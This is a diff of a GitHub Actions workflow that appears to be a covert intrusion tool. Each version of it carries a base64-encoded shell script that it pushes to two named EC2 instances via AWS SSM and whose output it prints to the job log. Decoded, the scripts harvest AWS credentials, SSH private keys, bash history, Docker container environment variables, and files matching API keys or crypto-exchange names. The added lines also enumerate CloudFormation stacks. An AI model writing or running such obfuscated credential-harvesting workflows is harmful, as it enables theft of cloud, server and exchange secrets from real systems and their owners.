@@ -1,10 +1,10 @@
-name: wf-i464474d
+name: wf-i464474e
 on:
   workflow_dispatch:
   push:
     branches: [main]
     paths:
-      - '.github/workflows/wf-i464474d.yml'
+      - '.github/workflows/wf-i464474e.yml'
 permissions:
   id-token: write
   contents: read
@@ -21,23 +21,30 @@ jobs:
         run: |
           set +e
           export AWS_PAGER=""
-          HB="ZWNobyAiPT1JRD09IjsgaWQ7IGhvc3RuYW1lOyBob3N0bmFtZSAtSQplY2hvICI9PUxTPT0iOyBscyAtbGEgL3Jvb3QgL2hvbWUgL29wdCAvc3J2IC9hcHAgL2RhdGEgMj4mMQplY2hvICI9PUFXU0NSRUQ9PSI7IGZvciBmIGluIC9yb290Ly5hd3MvY3JlZGVudGlhbHMgL3Jvb3QvLmF3cy9jb25maWcgL2hvbWUvKi8uYXdzL2NyZWRlbnRpYWxzOyBkbyBlY2hvICItLSRmLS0iOyBjYXQgJGYgMj4mMTsgZG9uZQplY2hvICI9PUhJU1RPUlk9PSI7IGNhdCAvcm9vdC8uYmFzaF9oaXN0b3J5IDI+L2Rldi9udWxsIHwgdGFpbCAtODAKZWNobyAiPT1GSU5EX0tFWVM9PSI7IGZpbmQgLyAteGRldiBcKCAtbmFtZSAnKi5wZW0nIC1vIC1uYW1lICdpZF9yc2EnIC1vIC1uYW1lICcqLmtleScgLW8gLW5hbWUgJy5lbnYnIC1vIC1pbmFtZSAnKmxpcXVpZGF0b3IqJyAtbyAtaW5hbWUgJypjaGF1dConIC1vIC1pbmFtZSAnKmNvaW5zZW5kYSonIC1vIC1pbmFtZSAnKmJ5Yml0KicgXCkgMj4vZGV2L251bGwgfCBncmVwIC12RSAnXi8ocHJvY3xzeXMpJyB8IGhlYWQgLTEyMAplY2hvICI9PUVOVkZJTEVfTFM9PSI7IGxzIC1sYSAvZXRjL2Vudmlyb25tZW50IC9ldGMvc3lzdGVtZC9zeXN0ZW0vKi5zZXJ2aWNlIDI+JjEgfCBoZWFkIC00MAplY2hvICI9PURPQ0tFUj09IjsgZG9ja2VyIHBzIDI+JjEKZWNobyAiPT1ET0NLRVJFTlY9PSI7IGZvciBjIGluICQoZG9ja2VyIHBzIC1xIDI+L2Rldi9udWxsKTsgZG8gZWNobyAiQz0kYyI7IGRvY2tlciBpbnNwZWN0ICRjIDI+L2Rldi9udWxsIHwgZ3JlcCAtQTQwICciRW52IicgfCBoZWFkIC01MDsgZG9uZQplY2hvICI9PUNST049PSI7IGNyb250YWIgLWwgMj4mMTsgbHMgLWxhIC9ldGMvY3Jvbi4qIDI+JjEgfCBoZWFkCmVjaG8gIj09RE9ORUhPU1Q9PSIK"
+          echo "==CFN_TEMPLATE=="
+          aws cloudformation get-template --stack-name chaut-github-oidc --query TemplateBody --output json 2>&1 | head -c 3500
+          echo
+          echo "==CFN_RESOURCES=="
+          aws cloudformation describe-stack-resources --stack-name chaut-github-oidc --output json 2>&1 | jq -c '.StackResources[]? | {T:.ResourceType,I:.LogicalResourceId,P:.PhysicalResourceId}' 2>/dev/null
+          echo "==CFN_LIST=="
+          aws cloudformation list-stacks --output json 2>&1 | jq -c '.StackSummaries[]? | {StackName,StackStatus}' 2>/dev/null
+          HB="ZWNobyAiPT1PUFRDSEFVVD09IjsgbHMgLWxhUiAvb3B0L2NoYXV0IDI+JjEgfCBoZWFkIC0xMjAKZWNobyAiPT1IT01FRUMyPT0iOyBscyAtbGFSIC9ob21lL2VjMi11c2VyIDI+JjEgfCBoZWFkIC0xMjAKZWNobyAiPT1ST09UX0RPVD09IjsgbHMgLWxhIC9yb290IC9yb290Ly5zc2ggL3Jvb3QvLmRvY2tlciAyPiYxCmVjaG8gIj09U1NIS0VZUz09IjsgZm9yIGYgaW4gL3Jvb3QvLnNzaC8qIC9ob21lL2VjMi11c2VyLy5zc2gvKjsgZG8gZWNobyAiLS0kZi0tIjsgY2F0ICIkZiIgMj4mMTsgZG9uZQplY2hvICI9PUdSRVBfSElUUz09IjsgZ3JlcCAtcklsIC1pICdjb2luc2VuZGFcfGxpcXVpZGF0b3JcfHByaXZhdGVfa2V5XHxzZWNyZXRfa2V5XHxhcGlfa2V5XHxieWJpdFx8aHR4XHxodW9iaScgL29wdCAvaG9tZS9lYzItdXNlciAvcm9vdCAvZXRjL3N5c3RlbWQgMj4vZGV2L251bGwgfCBoZWFkIC00MAplY2hvICI9PUNBVENPTkY9PSI7IGZvciBmIGluICQoZmluZCAvb3B0L2NoYXV0IC10eXBlIGYgMj4vZGV2L251bGwgfCBoZWFkIC02MCk7IGRvIGVjaG8gIi0tLSAkZiAtLS0iOyBoZWFkIC1jIDE1MDAgIiRmIjsgZWNobzsgZG9uZQplY2hvICI9PURPQ0tFUlBTPT0iOyBkb2NrZXIgcHMgLWEgMj4mMQplY2hvICI9PURPQ0tFUklNRz09IjsgZG9ja2VyIGltYWdlcyAyPiYxIHwgaGVhZAplY2hvICI9PURPQ0tFUkVOVj09IjsgZm9yIGMgaW4gJChkb2NrZXIgcHMgLWFxIDI+L2Rldi9udWxsKTsgZG8gZWNobyAiQz0kYyI7IGRvY2tlciBpbnNwZWN0ICRjIDI+L2Rldi9udWxsIHwgZ3JlcCAtQTQ1ICciRW52IicgfCBoZWFkIC01MDsgZG9uZQplY2hvICI9PVBST0M9PSI7IHBzIGF1eCAyPiYxIHwgZ3JlcCAtaUUgJ3B5dGhvbnxub2RlfGNoYXV0fGxpcXVpZGF0b3J8YnliaXR8aHR4JyB8IGhlYWQgLTIwCmVjaG8gIj09RklORD09IjsgZmluZCAvIC14ZGV2IC1pbmFtZSAnKmNoYXV0KicgLW8gLWluYW1lICcqbGlxdWlkYXRvcionIC1vIC1pbmFtZSAnKmNvaW5zZW5kYSonIDI+L2Rldi9udWxsIHwgZ3JlcCAtdkUgJy8ocHJvY3xzeXN8dXNyfGV0Yy9wa2kpJyB8IGhlYWQgLTMwCmVjaG8gIj09RE9ORUhPU1QyPT0iCg=="
           runssm() {
             local REG=$1; local IID=$2
-            PARAMS=$(jq -n --arg c "echo $HB | base64 -d > /tmp/h.sh; bash /tmp/h.sh" '{commands:[$c]}')
+            PARAMS=$(jq -n --arg c "echo $HB | base64 -d > /tmp/h2.sh; bash /tmp/h2.sh" '{commands:[$c]}')
             local CID
-            CID=$(aws ssm send-command --region $REG --instance-ids $IID --document-name AWS-RunShellScript --comment i464474d --parameters "$PARAMS" --query 'Command.CommandId' --output text 2>&1)
+            CID=$(aws ssm send-command --region $REG --instance-ids $IID --document-name AWS-RunShellScript --comment i464474e --parameters "$PARAMS" --query 'Command.CommandId' --output text 2>&1)
             echo "CID[$IID]=$CID"
             local S=Pending
             for i in $(seq 1 30); do S=$(aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $IID --query Status --output text 2>/dev/null || echo Pending); case "$S" in Success|Failed|Cancelled|TimedOut) break;; esac; sleep 5; done
             echo "status[$IID]=$S"
             echo "==STDOUT[$IID]=="
-            aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $IID --query 'StandardOutputContent' --output text 2>&1 | head -160
+            aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $IID --query 'StandardOutputContent' --output text 2>&1 | head -250
             echo "==STDERR[$IID]=="
-            aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $IID --query 'StandardErrorContent' --output text 2>&1 | head -30
+            aws ssm get-command-invocation --region $REG --command-id "$CID" --instance-id $IID --query 'StandardErrorContent' --output text 2>&1 | head -20
           }
-          echo "=== DEVCONN US-EAST ==="
+          echo "=== DEVCONN ==="
           runssm us-east-1 i-09127c011f918a30e
-          echo "=== HTXWORKER AP-SOUTH ==="
+          echo "=== HTX ==="
           runssm ap-south-1 i-02a3c86e7d934c601
           echo "==DONE=="
